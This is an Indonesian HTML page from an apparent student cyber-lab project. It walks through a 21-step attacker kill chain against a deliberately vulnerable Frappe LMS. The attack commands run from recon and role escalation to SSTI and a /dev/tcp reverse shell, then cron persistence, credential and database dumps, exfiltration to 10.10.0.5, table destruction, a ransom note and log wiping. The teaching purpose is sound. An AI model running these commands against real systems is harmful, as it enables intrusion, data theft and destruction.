@@ -1,0 +1,337 @@
+<!doctype html>
+<html lang="id">
+<head>
+<meta charset="utf-8">
+<meta name="viewport" content="width=device-width, initial-scale=1">
+<title>03: Sudut Pandang Penyerang (Red Team) — SkyLearn Lab</title>
+<link rel="stylesheet" href="assets/style.css">
+</head>
+<body>
+<div class="layout">
+  <aside>
+    <a class="brand" href="index.html"><span class="dot"></span> SKYLEARN-LAB</a>
+    <nav>
+      <a href="index.html"><span class="n">◆</span> Beranda</a>
+      <div class="nav-sep">Infrastruktur Lab</div>
+      <a href="00-arsitektur.html"><span class="n">00</span> Arsitektur &amp; Topologi</a>
+      <a href="01-infra-lms-vm.html"><span class="n">01</span> Infra — LMS VM</a>
+      <a href="02-infra-db-vm.html"><span class="n">02</span> Infra — DB VM</a>
+      <div class="nav-sep">3 Sudut Pandang</div>
+      <a href="03-redteam.html" class="active"><span class="n">03</span> Penyerang (Red Team)</a>
+      <a href="04-soc.html"><span class="n">04</span> SOC / Blue Team</a>
+      <a href="05-total.html"><span class="n">05</span> Total (Per Langkah)</a>
+      <div class="nav-sep">Distribusi Lab</div>
+      <a href="06-instalasi.html"><span class="n">06</span> Instalasi (OVA)</a>
+    </nav>
+    <div class="side-note">
+      Repo Utama Kelompok 11:<br><strong>github.com/iifianxx/skylearn-incident-demo</strong><br><br>
+      Infrastruktur + Red Team + SOC/Blue Team + Pemetaan Total (67 bukti tangkapan layar).
+    </div>
+  </aside>
+
+  <main>
+    <div class="progress">
+      <span>Red Team 21 steps</span>
+      <div class="bar"><i id="barFill"></i></div>
+      <span id="barText">0 / 0</span>
+    </div>
+
+    <header class="hero">
+      <div class="kicker red">03 &middot; Sudut Pandang Penyerang (Red Team)</div>
+      <h1>Kill Chain Penyerang: 21 Langkah Eksploitasi SkyLearn LMS</h1>
+      <p>Dokumentasi kronologis murni dari perspektif penyerang (tanpa tampilan SIEM) mengikuti 7 fase <strong>Cyber Kill Chain</strong>. Seluruh 21 langkah telah diselaraskan penuh dengan rantai kerentanan aplikasi (<code>get_lms_settings</code> &rarr; BAC <code>update_profile_settings</code> &rarr; SSTI Laporan PDF) serta 25 tangkapan layar eksekusi asli.</p>
+    </header>
+
+    <div class="callout warn"><strong>Batas Etika &amp; Sinkronisasi Lab:</strong> Seluruh pengujian dijalankan di dalam jaringan lab terisolasi dengan data mahasiswa sintetis. Alamat target pada bukti tangkapan layar (<code>192.168.43.159</code> / <code>10.10.206.21</code> pada interface lab maupun <code>10.10.0.10</code> pada jaringan Host-Only OVA) merujuk pada layanan WAF + Frappe <code>LMS-VM</code> yang sama.</div>
+
+    <section id="rt-phase-01">
+      <div class="sec-head"><span class="sec-num">01</span><h2>Fase 1 — Reconnaissance &amp; Information Disclosure (Langkah 01–06)</h2></div>
+      <p class="lead">Pemindaian layanan publik, identifikasi teknologi Frappe/Jinja2, enumerasi direktori &amp; endpoint API, hingga penemuan kebocoran kredensial bawaan pada get_lms_settings (CWE-200).</p>
+      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="rt01">
+          <div>
+            <div class="step-title">Langkah 01 &mdash; Port Scanning (Nmap)</div>
+            <div class="step-sub">Memindai port terbuka dan versi layanan pada server target LMS</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="codeblock"><div class="code-top"><span>Langkah 01 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>nmap -sV -sC 192.168.43.159</code></pre></div>
+          <figure class="shot"><img src="assets/results/s01-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 01 - Port Scanning (Nmap)"><figcaption><strong>Bukti Eksekusi Langkah 01 (1/1):</strong> Port Scanning (Nmap).</figcaption></figure>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="rt02">
+          <div>
+            <div class="step-title">Langkah 02 &mdash; Technology Fingerprinting (WhatWeb)</div>
+            <div class="step-sub">Mengidentifikasi teknologi web server, framework, dan header aplikasi</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="codeblock"><div class="code-top"><span>Langkah 02 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>whatweb -v http://192.168.43.159</code></pre></div>
+          <figure class="shot"><img src="assets/results/s02-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 02 - Technology Fingerprinting (WhatWeb)"><figcaption><strong>Bukti Eksekusi Langkah 02 (1/1):</strong> Technology Fingerprinting (WhatWeb).</figcaption></figure>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="rt03">
+          <div>
+            <div class="step-title">Langkah 03 &mdash; Web Vulnerability Scanning (Nikto)</div>
+            <div class="step-sub">Memindai kerentanan web, misconfig, dan file sensitif pada server</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="codeblock"><div class="code-top"><span>Langkah 03 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>nikto -h http://192.168.43.159</code></pre></div>
+          <figure class="shot"><img src="assets/results/s03-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 03 - Web Vulnerability Scanning (Nikto)"><figcaption><strong>Bukti Eksekusi Langkah 03 (1/1):</strong> Web Vulnerability Scanning (Nikto).</figcaption></figure>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="rt04">
+          <div>
+            <div class="step-title">Langkah 04 &mdash; Directory Brute-Force (Gobuster)</div>
+            <div class="step-sub">Menemukan direktori dan path tersembunyi pada web LMS</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="codeblock"><div class="code-top"><span>Langkah 04 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>gobuster dir -u http://192.168.43.159 -w /usr/share/wordlists/dirb/common.txt</code></pre></div>
+          <figure class="shot"><img src="assets/results/s04-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 04 - Directory Brute-Force (Gobuster)"><figcaption><strong>Bukti Eksekusi Langkah 04 (1/1):</strong> Directory Brute-Force (Gobuster).</figcaption></figure>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="rt05">
+          <div>
+            <div class="step-title">Langkah 05 &mdash; API Endpoint Enumeration (ffuf)</div>
+            <div class="step-sub">Mengenumerasi endpoint API internal Frappe LMS yang dapat diakses</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="codeblock"><div class="code-top"><span>Langkah 05 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>ffuf -u http://192.168.43.159/api/method/lms.lms.api.FUZZ -w lms_methods.txt</code></pre></div>
+          <figure class="shot"><img src="assets/results/s05-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 05 - API Endpoint Enumeration (ffuf)"><figcaption><strong>Bukti Eksekusi Langkah 05 (1/1):</strong> API Endpoint Enumeration (ffuf).</figcaption></figure>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="rt06">
+          <div>
+            <div class="step-title">Langkah 06 &mdash; Information Disclosure (Kebocoran Endpoint API LMS)</div>
+            <div class="step-sub">Mengambil default password dan format akun mahasiswa tanpa autentikasi (CWE-200)</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="codeblock"><div class="code-top"><span>Langkah 06 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>curl -s http://192.168.43.159/api/method/lms.lms.api.get_lms_settings</code></pre></div>
+          <figure class="shot"><img src="assets/results/s06-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 06 - Information Disclosure (Kebocoran Endpoint API LMS)"><figcaption><strong>Bukti Eksekusi Langkah 06 (1/1):</strong> Information Disclosure (Kebocoran Endpoint API LMS).</figcaption></figure>
+        </div>
+      </div>
+    </section>    <section id="rt-phase-02">
+      <div class="sec-head"><span class="sec-num">02</span><h2>Fase 2 &amp; 3 — Initial Access via Leaked Credentials (Langkah 07)</h2></div>
+      <p class="lead">Pemanfaatan format akun mahasiswa dan default password yang bocor pada Fase 1 untuk masuk secara sah ke portal SkyLearn LMS.</p>
+      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="rt07">
+          <div>
+            <div class="step-title">Langkah 07 &mdash; Initial Access - Login Akun Mahasiswa (Kredensial Bocor)</div>
+            <div class="step-sub">Masuk ke portal LMS memakai kredensial default yang bocor dari Fase 1</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="codeblock"><div class="code-top"><span>Langkah 07 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>POST http://192.168.43.159/api/method/login (adi.munawir231027@student... / Mahasiswa123!)</code></pre></div>
+          <div class="rule-grid"><figure class="shot"><img src="assets/results/s07-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 07 - Initial Access - Login Akun Mahasiswa (Kredensial Bocor)"><figcaption><strong>Bukti Eksekusi Langkah 07 (1/2):</strong> Initial Access - Login Akun Mahasiswa (Kredensial Bocor).</figcaption></figure><figure class="shot"><img src="assets/results/s07-attack-2.png" loading="lazy" alt="Bukti Eksekusi Langkah 07 - Initial Access - Login Akun Mahasiswa (Kredensial Bocor)"><figcaption><strong>Bukti Eksekusi Langkah 07 (2/2):</strong> Initial Access - Login Akun Mahasiswa (Kredensial Bocor).</figcaption></figure></div>
+        </div>
+      </div>
+    </section>    <section id="rt-phase-03">
+      <div class="sec-head"><span class="sec-num">03</span><h2>Fase 4A — Privilege Escalation: Broken Access Control (Langkah 08)</h2></div>
+      <p class="lead">Penyalahgunaan kelemahan Mass Assignment pada endpoint update_profile_settings dengan menyisipkan atribut roles untuk menaikkan hak akses akun mahasiswa menjadi Instructor (CWE-285).</p>
+      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="rt08">
+          <div>
+            <div class="step-title">Langkah 08 &mdash; Broken Access Control / BAC (Mass Assignment &amp; Role Escalation)</div>
+            <div class="step-sub">Menaikkan hak akses akun Mahasiswa menjadi Instructor via injeksi field roles (CWE-285)</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="codeblock"><div class="code-top"><span>Langkah 08 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>fetch(&quot;http://192.168.43.159/api/method/lms.lms.api.update_profile_settings&quot;, {method:&quot;POST&quot;, body:&#x27;{&quot;settings&quot;:&quot;{\&quot;roles\&quot;:[\&quot;Instructor\&quot;]}&quot;}&#x27;})</code></pre></div>
+          <div class="rule-grid"><figure class="shot"><img src="assets/results/s08-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 08 - Broken Access Control / BAC (Mass Assignment &amp; Role Escalation)"><figcaption><strong>Bukti Eksekusi Langkah 08 (1/2):</strong> Broken Access Control / BAC (Mass Assignment &amp; Role Escalation).</figcaption></figure><figure class="shot"><img src="assets/results/s08-attack-2.png" loading="lazy" alt="Bukti Eksekusi Langkah 08 - Broken Access Control / BAC (Mass Assignment &amp; Role Escalation)"><figcaption><strong>Bukti Eksekusi Langkah 08 (2/2):</strong> Broken Access Control / BAC (Mass Assignment &amp; Role Escalation).</figcaption></figure></div>
+        </div>
+      </div>
+    </section>    <section id="rt-phase-04">
+      <div class="sec-head"><span class="sec-num">04</span><h2>Fase 4B — Exploitation: Jinja2 SSTI pada Laporan PDF &amp; Reverse Shell (Langkah 09–10)</h2></div>
+      <p class="lead">Menggunakan hak akses Instructor untuk membuka fitur Laporan Akademik (save_report_draft &amp; generate_pdf_report) yang merender template Jinja2 tanpa sandbox (CVE-2019-8341) hingga memperoleh sesi shell interaktif pada container LMS.</p>
+      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="rt09">
+          <div>
+            <div class="step-title">Langkah 09 &mdash; Server-Side Template Injection / SSTI (Jinja2)</div>
+            <div class="step-sub">Mengeksekusi kode Python arbitrer di server melalui template Jinja2 tanpa sanitasi (CVE-2019-8341)</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="codeblock"><div class="code-top"><span>Langkah 09 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>Payload {{7*7}} &amp; {% set x=self._TemplateReference__context...Popen(...) %} di Laporan Akademik (Generate PDF)</code></pre></div>
+          <figure class="shot"><img src="assets/results/s09-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 09 - Server-Side Template Injection / SSTI (Jinja2)"><figcaption><strong>Bukti Eksekusi Langkah 09 (1/1):</strong> Server-Side Template Injection / SSTI (Jinja2).</figcaption></figure>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="rt10">
+          <div>
+            <div class="step-title">Langkah 10 &mdash; Reverse Shell &amp; Remote Code Execution (RCE)</div>
+            <div class="step-sub">Membuka sesi shell interaktif dari container LMS ke mesin penyerang (Kali)</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="codeblock"><div class="code-top"><span>Langkah 10 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>bash -i &gt;&amp; /dev/tcp/10.10.0.5/4444 0&gt;&amp;1</code></pre></div>
+          <figure class="shot"><img src="assets/results/s10-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 10 - Reverse Shell &amp; Remote Code Execution (RCE)"><figcaption><strong>Bukti Eksekusi Langkah 10 (1/1):</strong> Reverse Shell &amp; Remote Code Execution (RCE).</figcaption></figure>
+        </div>
+      </div>
+    </section>    <section id="rt-phase-05">
+      <div class="sec-head"><span class="sec-num">05</span><h2>Fase 5 — Post-Exploitation, Credential Harvesting &amp; Persistence (Langkah 11–13)</h2></div>
+      <p class="lead">Enumerasi lingkungan internal container, pembacaan kredensial plaintext MariaDB &amp; PostgreSQL dari sites/lms.localhost/site_config.json (CWE-312), serta pemasangan persistensi jadwal crontab.</p>
+      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="rt11">
+          <div>
+            <div class="step-title">Langkah 11 &mdash; Post-Exploitation System Enumeration (Internal Recon)</div>
+            <div class="step-sub">Mengetahui identitas user, hak akses, hostname, dan lingkungan container target</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="codeblock"><div class="code-top"><span>Langkah 11 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>whoami; id; hostname; uname -a</code></pre></div>
+          <figure class="shot"><img src="assets/results/s11-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 11 - Post-Exploitation System Enumeration (Internal Recon)"><figcaption><strong>Bukti Eksekusi Langkah 11 (1/1):</strong> Post-Exploitation System Enumeration (Internal Recon).</figcaption></figure>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="rt12">
+          <div>
+            <div class="step-title">Langkah 12 &mdash; Credential Harvesting (Pembacaan site_config.json)</div>
+            <div class="step-sub">Mencuri kredensial MariaDB, PostgreSQL, dan secret key dalam bentuk plaintext (CWE-312)</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="codeblock"><div class="code-top"><span>Langkah 12 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>cat ~/frappe-bench/sites/lms.localhost/site_config.json</code></pre></div>
+          <figure class="shot"><img src="assets/results/s12-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 12 - Credential Harvesting (Pembacaan site_config.json)"><figcaption><strong>Bukti Eksekusi Langkah 12 (1/1):</strong> Credential Harvesting (Pembacaan site_config.json).</figcaption></figure>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="rt13">
+          <div>
+            <div class="step-title">Langkah 13 &mdash; Persistence via Crontab</div>
+            <div class="step-sub">Mempertahankan akses reverse shell secara otomatis setiap menit jika koneksi terputus</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="codeblock"><div class="code-top"><span>Langkah 13 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>echo &quot;* * * * * bash -i &gt;&amp; /dev/tcp/10.10.0.5/4444 0&gt;&amp;1&quot; | crontab -</code></pre></div>
+          <figure class="shot"><img src="assets/results/s13-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 13 - Persistence via Crontab"><figcaption><strong>Bukti Eksekusi Langkah 13 (1/1):</strong> Persistence via Crontab.</figcaption></figure>
+        </div>
+      </div>
+    </section>    <section id="rt-phase-06">
+      <div class="sec-head"><span class="sec-num">06</span><h2>Fase 6 — Lateral Movement &amp; Dual Database Collection (Langkah 14–15)</h2></div>
+      <p class="lead">Ekstraksi tabel akun tabUser/__Auth pada MariaDB internal diikuti pivot jaringan menuju DB-VM PostgreSQL (10.10.0.3) untuk mendump database akademik skylearn_corp (CWE-284).</p>
+      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="rt14">
+          <div>
+            <div class="step-title">Langkah 14 &mdash; MariaDB Enumeration &amp; Credential Dump (tabUser / __Auth)</div>
+            <div class="step-sub">Mengenumerasi tabel internal Frappe serta mengambil data akun dan hash password user</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="codeblock"><div class="code-top"><span>Langkah 14 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>mysql -h mariadb -u _52200cc50a88a5e9 -pLpjhd1ntrNjRN28e _52200cc50a88a5e9 -e &quot;SHOW TABLES; SELECT name, email FROM tabUser; SELECT * FROM __Auth;&quot;</code></pre></div>
+          <div class="rule-grid"><figure class="shot"><img src="assets/results/s14-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 14 - MariaDB Enumeration &amp; Credential Dump (tabUser / __Auth)"><figcaption><strong>Bukti Eksekusi Langkah 14 (1/2):</strong> MariaDB Enumeration &amp; Credential Dump (tabUser / __Auth).</figcaption></figure><figure class="shot"><img src="assets/results/s14-attack-2.png" loading="lazy" alt="Bukti Eksekusi Langkah 14 - MariaDB Enumeration &amp; Credential Dump (tabUser / __Auth)"><figcaption><strong>Bukti Eksekusi Langkah 14 (2/2):</strong> MariaDB Enumeration &amp; Credential Dump (tabUser / __Auth).</figcaption></figure></div>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="rt15">
+          <div>
+            <div class="step-title">Langkah 15 &mdash; Lateral Movement &amp; Dump PostgreSQL SkyLearn (10.10.0.3)</div>
+            <div class="step-sub">Berpindah ke server database akademik (10.10.0.3) dan mendump 5.000 data mahasiswa &amp; 30.000 nilai (CWE-284)</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="codeblock"><div class="code-top"><span>Langkah 15 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>PGPASSWORD=&#x27;SkyL3arn@ppP4ss&#x27; psql -h 10.10.0.3 -U skylearn_app -d skylearn_corp -c &quot;\dt&quot; &amp;&amp; pg_dump -h 10.10.0.3 -U skylearn_app skylearn_corp &gt; /tmp/loot_skylearn_full.sql</code></pre></div>
+          <div class="rule-grid"><figure class="shot"><img src="assets/results/s15-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 15 - Lateral Movement &amp; Dump PostgreSQL SkyLearn (10.10.0.3)"><figcaption><strong>Bukti Eksekusi Langkah 15 (1/2):</strong> Lateral Movement &amp; Dump PostgreSQL SkyLearn (10.10.0.3).</figcaption></figure><figure class="shot"><img src="assets/results/s15-attack-2.png" loading="lazy" alt="Bukti Eksekusi Langkah 15 - Lateral Movement &amp; Dump PostgreSQL SkyLearn (10.10.0.3)"><figcaption><strong>Bukti Eksekusi Langkah 15 (2/2):</strong> Lateral Movement &amp; Dump PostgreSQL SkyLearn (10.10.0.3).</figcaption></figure></div>
+        </div>
+      </div>
+    </section>    <section id="rt-phase-07">
+      <div class="sec-head"><span class="sec-num">07</span><h2>Fase 7 — Actions on Objectives: Exfiltration, Destruction &amp; Cover Tracks (Langkah 16–21)</h2></div>
+      <p class="lead">Pengarsipan hasil dump di /tmp, enkripsi arsip dengan OpenSSL AES-256, eksfiltrasi keluar ke port 5555, penghapusan tabel database (penyebab kegagalan login pukul 14:05 WIB), penulisan pesan tebusan simulasi, dan penghapusan jejak lokal.</p>
+      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="rt16">
+          <div>
+            <div class="step-title">Langkah 16 &mdash; Data Staging &amp; Archiving di /tmp</div>
+            <div class="step-sub">Mengumpulkan dan mengarsipkan seluruh hasil dump database sebelum dienkripsi &amp; dieksfiltrasi</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="codeblock"><div class="code-top"><span>Langkah 16 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>tar czf /tmp/loot_all.tar.gz -C /tmp loot_mariadb.txt loot_skylearn_full.sql loot_mahasiswa.csv loot_nilai.csv</code></pre></div>
+          <figure class="shot"><img src="assets/results/s16-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 16 - Data Staging &amp; Archiving di /tmp"><figcaption><strong>Bukti Eksekusi Langkah 16 (1/1):</strong> Data Staging &amp; Archiving di /tmp.</figcaption></figure>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="rt17">
+          <div>
+            <div class="step-title">Langkah 17 &mdash; Simulasi Ransomware - Enkripsi Data (OpenSSL AES-256)</div>
+            <div class="step-sub">Mengenkripsi arsip data hasil curian sebagai bagian dari simulasi ransomware</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="codeblock"><div class="code-top"><span>Langkah 17 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>openssl enc -aes-256-cbc -salt -pbkdf2 -in /tmp/loot_all.tar.gz -out /tmp/loot_encrypted.bin -pass pass:Str0ngP@ssw0rd2026</code></pre></div>
+          <figure class="shot"><img src="assets/results/s17-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 17 - Simulasi Ransomware - Enkripsi Data (OpenSSL AES-256)"><figcaption><strong>Bukti Eksekusi Langkah 17 (1/1):</strong> Simulasi Ransomware - Enkripsi Data (OpenSSL AES-256).</figcaption></figure>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="rt18">
+          <div>
+            <div class="step-title">Langkah 18 &mdash; Data Exfiltration (Eksfiltrasi Data Terenkripsi)</div>
+            <div class="step-sub">Mengirimkan file hasil dump terenkripsi keluar dari container LMS ke mesin penyerang</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="codeblock"><div class="code-top"><span>Langkah 18 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>cat /tmp/loot_encrypted.bin &gt; /dev/tcp/10.10.0.5/5555</code></pre></div>
+          <figure class="shot"><img src="assets/results/s18-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 18 - Data Exfiltration (Eksfiltrasi Data Terenkripsi)"><figcaption><strong>Bukti Eksekusi Langkah 18 (1/1):</strong> Data Exfiltration (Eksfiltrasi Data Terenkripsi).</figcaption></figure>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="rt19">
+          <div>
+            <div class="step-title">Langkah 19 &mdash; Database Destruction (TRUNCATE PostgreSQL &amp; DELETE MariaDB)</div>
+            <div class="step-sub">Menghapus seluruh data akademik di PostgreSQL dan seluruh akun user LMS di MariaDB</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="codeblock"><div class="code-top"><span>Langkah 19 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>TRUNCATE mahasiswa, nilai_akademik, dosen CASCADE; / DELETE FROM tabUser WHERE name != &#x27;Administrator&#x27;;</code></pre></div>
+          <figure class="shot"><img src="assets/results/s19-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 19 - Database Destruction (TRUNCATE PostgreSQL &amp; DELETE MariaDB)"><figcaption><strong>Bukti Eksekusi Langkah 19 (1/1):</strong> Database Destruction (TRUNCATE PostgreSQL &amp; DELETE MariaDB).</figcaption></figure>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="rt20">
+          <div>
+            <div class="step-title">Langkah 20 &mdash; Pembuatan Ransom Note (RANSOM_NOTE.txt)</div>
+            <div class="step-sub">Meninggalkan pesan tebusan ransomware di server target</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="codeblock"><div class="code-top"><span>Langkah 20 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>cat &gt; /tmp/RANSOM_NOTE.txt &lt;&lt;&#x27;EOF&#x27; ... YOUR DATA HAS BEEN ENCRYPTED ... EOF</code></pre></div>
+          <figure class="shot"><img src="assets/results/s20-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 20 - Pembuatan Ransom Note (RANSOM_NOTE.txt)"><figcaption><strong>Bukti Eksekusi Langkah 20 (1/1):</strong> Pembuatan Ransom Note (RANSOM_NOTE.txt).</figcaption></figure>
+        </div>
+      </div>      <div class="step">
+        <div class="step-head">
+          <input class="step-check" type="checkbox" data-step="rt21">
+          <div>
+            <div class="step-title">Langkah 21 &mdash; Anti-Forensics / Cover Tracks (Hapus Jejak &amp; Log)</div>
+            <div class="step-sub">Menghapus riwayat perintah shell, mengosongkan log aplikasi, menghapus file sementara, dan mencabut cron</div>
+          </div>
+        </div>
+        <div class="step-body">
+          <div class="codeblock"><div class="code-top"><span>Langkah 21 · Aktivitas / Command Pengujian</span><button class="copy-btn">Copy</button></div><pre><code>history -c; export HISTFILE=/dev/null; &gt; ~/frappe-bench/logs/worker.log; rm -f /tmp/loot_*; crontab -r</code></pre></div>
+          <figure class="shot"><img src="assets/results/s21-attack-1.png" loading="lazy" alt="Bukti Eksekusi Langkah 21 - Anti-Forensics / Cover Tracks (Hapus Jejak &amp; Log)"><figcaption><strong>Bukti Eksekusi Langkah 21 (1/1):</strong> Anti-Forensics / Cover Tracks (Hapus Jejak &amp; Log).</figcaption></figure>
+        </div>
+      </div>
+    </section>
+
+    <div class="pager">
+      <a href="02-infra-db-vm.html">&larr; 02 &middot; Infrastruktur DB-VM</a>
+      <a href="04-soc.html">04 &middot; Sudut Pandang SOC / Blue Team &rarr;</a>
+    </div>
+  </main>
+</div>
+<script src="assets/app.js"></script>
+</body>
+</html>
